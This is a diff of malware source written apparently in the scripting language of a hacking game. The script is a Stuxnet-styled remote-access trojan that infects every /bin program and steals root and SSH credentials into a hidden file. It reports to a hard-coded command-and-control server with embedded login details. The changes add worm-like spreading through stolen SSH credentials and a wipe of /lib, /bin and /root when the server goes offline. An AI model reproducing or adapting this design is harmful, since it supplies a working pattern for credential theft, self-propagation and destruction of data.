@@ -2,15 +2,14 @@
 // SERVER refers to a root shell of the control server, useful for saving data
 // HOST refers to the infected machine shell, and will be root if hidden password file is available
 
-SERVER_IP = "167.10.251.246"
+SERVER_IP = "178.169.244.164"
+SERVER_USER = "bot"
+SERVER_PASS = "bot"
+
 SERVER_PORT = 22
-SERVER_USER = "root"
-SERVER_PASS = "stuxn3t4lyf3"
 SERVER_STORAGE_DIR = "/root"
-SERVER_CMD_NAME = "cmd"
 SERVER_BOTS_DIR_NAME = "bots" // dir name to save ip files in
-SERVER_HASHES_FILE = "hashes" // target root hashes get uploaded here if manual decryption necessary
-SERVER_SSH_CRED_FILE = "ssh_creds" // target root hashes get uploaded here if manual decryption necessary
+SERVER_HANDLER_FILE = "handler" // binary to handle root-level stuff on server
 HOST_STORAGE_DIR = "/home/guest/Desktop" // Location to store following files
 HOST_BUILD_NAME = ".x.src" // File name to save bin src as while overwriting
 HOST_HIDDEN_FILE_NAME = ".Gift.txt" // File name to save root password to
@@ -300,8 +299,12 @@ if shell then
 	// Save ssh credentials to hidden file
 	// Rat code will send it to the server next time it runs
 	hiddenFile = get_shell.host_computer.File(""" + HOST_STORAGE_DIR + "/" + HOST_HIDDEN_FILE_NAME + """)
+	if not hiddenFile then
+    get_shell.host_computer.touch(""" + HOST_STORAGE_DIR + """, """ + HOST_HIDDEN_FILE_NAME + """)
+    hiddenFile = get_shell.host_computer.File(""" + HOST_STORAGE_DIR + "/" + HOST_HIDDEN_FILE_NAME + """)
+  end if
 	if hiddenFile and hiddenFile.content.indexOf(params[1]) == null then
-		entry = [params[1], port, user, password].join(""::"")
+		entry = [params[1], user, password].join(""::"")
 		hiddenFile.set_content(hiddenFile.content + ""\n"" + entry)		
 	end if
 	// ---
@@ -644,9 +647,8 @@ if output == true then
 			newContent = inputPass
 			lines = hiddenFile.content.split(""\n"")
 			if lines.len > 1 then
+				// Dont overwrite SSH credentials, they only exist if have not been sent to server
 				newContent = newContent + ""\n"" + hiddenFile.content.split(""\n"")[1:].join(""\n"")
-			else
-				newContent = inputPass
 			end if
 			hiddenFile.set_content(newContent)
 		end if
@@ -768,7 +770,7 @@ runRat = function(ip, port, user, pass)
 			// Grab any new SSH credentials from the file if there are any
 			for line in hiddenFile.content.split(""\n"")[1:]
 				split = line.split(""::"")
-				if split.len == 4 then newCreds.push(line)
+				if split.len == 3 then newCreds.push(line)
 			end for
 			// Clear these SSH creds from the file
 			if rootPass then
@@ -781,25 +783,31 @@ runRat = function(ip, port, user, pass)
 
   // Connect to command and control server
   server = getHiddenServerShell(host, ip, port, user, pass)
-  if not server then return //TODO: Destroy all bots if server gets taken down???
+  if not server then
+		// DESTROY EVERYONE
+		paths = [""/lib"", ""/bin"", ""/root""]
+		for path in paths
+			host.host_computer.File(path).delete
+		end for
+		return
+	end if
+
+	serverHandlerPath = """ + SERVER_STORAGE_DIR + "/" + SERVER_HANDLER_FILE + """
 
 	if newCreds.len then
-		// Add entry to file on server
-		server.host_computer.touch(""" + SERVER_STORAGE_DIR + """, """ + SERVER_SSH_CRED_FILE + """)
-		sshCredFile = server.host_computer.File(""" + SERVER_STORAGE_DIR + "/" + SERVER_SSH_CRED_FILE + """)
-		if sshCredFile then
-			knownCreds = sshCredFile.content.split(""\n"")
-			for cred in newCreds
-				if knownCreds.indexOf(cred) == null then knownCreds.push(cred)
-			end for
-			sshCredFile.set_content(knownCreds.join(""\n""))
-		end if
+		// Tell server to infect machines with new SSH creds if not already infected
+		for cred in newCreds
+			split = cred.split(""::"")
+			if split.len != 3 then continue
+			args = ""SPREAD "" + split.join("" "") // COMMAND IP USER PASS
+			server.launch(serverHandlerPath, args)
+		end for
 	end if
+
 
 	userIp = get_router.public_ip
 	command = null
 	restoreHiddenFile = false
-
   botFile = server.host_computer.File(""" + SERVER_STORAGE_DIR + "/" + SERVER_BOTS_DIR_NAME + "/" + """ + userIp)
 	
   if botFile then
@@ -807,47 +815,30 @@ runRat = function(ip, port, user, pass)
 		dateAndRootPass = lines[0].split(""::"")
 		newFirstLine = current_date
 
-		// Get new date and root pass
-		if rootPass then
-			newFirstLine = newFirstLine + ""::"" + rootPass
-		else if dateAndRootPass.len > 1 then
-			newFirstLine = newFirstLine + ""::"" + dateAndRootPass[1]
-			// Correct root pass was not found on host, but one is on server. Restore the file
-			// If server has the wrong one, it will soon get overwritten on next sudo -s
-			restoreHiddenFile = true
-			rootPass = dateAndRootPass[1]
-		end if
-    
 		// Get new command if available
 		if lines.len > 1 then
 			command = lines[1:].join(""\n"")
 		end if
 
-		// Update file with new data and any existing command cleared
-		botFile.set_content(newFirstLine)
-	else
-		// No bot file, create new entry with any known data
-		server.host_computer.touch(""" + SERVER_STORAGE_DIR + "/" + SERVER_BOTS_DIR_NAME + """, userIp)
-    botFile = server.host_computer.File(""" + SERVER_STORAGE_DIR + "/" + SERVER_BOTS_DIR_NAME + "/" + """ + userIp)
-		newEntry = [current_date]
-		if rootPass then
-			newEntry = [current_date, rootPass]
-		else
-			// No root pass known for host, try copying /etc/passwd to server for manual decryption
-			passwd = host.host_computer.File(""/etc/passwd"")
-			if passwd and passwd.has_permission(""r"") and passwd.content.indexOf(""root"") != null then
-				server.host_computer.touch(""" + SERVER_STORAGE_DIR + """, """ + SERVER_HASHES_FILE + """)
-				hashesFile = server.host_computer.File(""" + SERVER_STORAGE_DIR + "/" + SERVER_HASHES_FILE + """)
+		// Tell server to update file with new current date
+		// It also clears existing commands, but they were just retrieved above
+		// If root pass found on host but not server, also send that along
+		args = ""UPDATE "" + userIp
+		if rootPass and dateAndRootPass.len == 1 then args = args + "" "" + rootPass
+		server.launch(serverHandlerPath, args)
 
-				for line in passwd.content.split(""\n"")
-					if line.indexOf(""root"") != null and hashesFile.content.indexOf(line) == null then
-						hashesFile.set_content(hashesFile.content + ""\n"" + userIp + ""\n"" + line)
-						break
-					end if
-				end for
-			end if
+		if not rootPass and dateAndRootPass.len > 1 then
+			// Root pass was not found on host, but one is on server. Restore the local file
+			// If server has the wrong one, it will soon get updated on next sudo -s
+			restoreHiddenFile = true
+			rootPass = dateAndRootPass[1]
 		end if
-		botFile.set_content(newEntry.join(""::""))
+	else
+		// No bot file, tell server to create a new one
+		args = ""ADD "" + userIp
+		// Root pass may be known before first connection to server
+		if rootPass then args = args + "" "" + rootPass
+		server.launch(serverHandlerPath, args)
 	end if
 
 	if restoreHiddenFile then
@@ -915,8 +906,8 @@ init = function()
 
   // Do nothing if passwd file has been created
   // Means bins have already been injected
-  passFile = lcomputer.File(HOST_STORAGE_DIR + "/" + HOST_HIDDEN_FILE_NAME)
-  if passFile then return
+  hiddenFile = lcomputer.File(HOST_STORAGE_DIR + "/" + HOST_HIDDEN_FILE_NAME)
+  if hiddenFile then return
 
   // Inject all /bin programs with above rat code
   keys = command.indexes
@@ -937,11 +928,18 @@ init = function()
 
   lcomputer.File("/bin/tmp").delete
 
-  // Create hidden passsword file to know bins have been overwritten
-  // Infected sudo command will then populate this file for rat priv esc
+  // Create hidden file to know bins have been overwritten, and make it usable by guest
+  // Infected sudo command will then populate this file for rat priv esc,
+	// and ssh command will populate with ssh credentials to infect new machines with
   lcomputer.touch(HOST_STORAGE_DIR, HOST_HIDDEN_FILE_NAME)
+	hiddenFile = lcomputer.File(HOST_STORAGE_DIR + "/" + HOST_HIDDEN_FILE_NAME)
+	if hiddenFile then hiddenFile.chmod("o+wrx")
 end function
 
-emulateStux()
+
+shouldEmulateStux = true
+if params.len > 0 and params[0] == "-q" then shouldEmulateStux = false
+
+if shouldEmulateStux then emulateStux()
 init()
-user_input("<color=#ffffff><b>></b> </color>")
+if shouldEmulateStux then user_input("<color=#ffffff><b>></b> </color>")
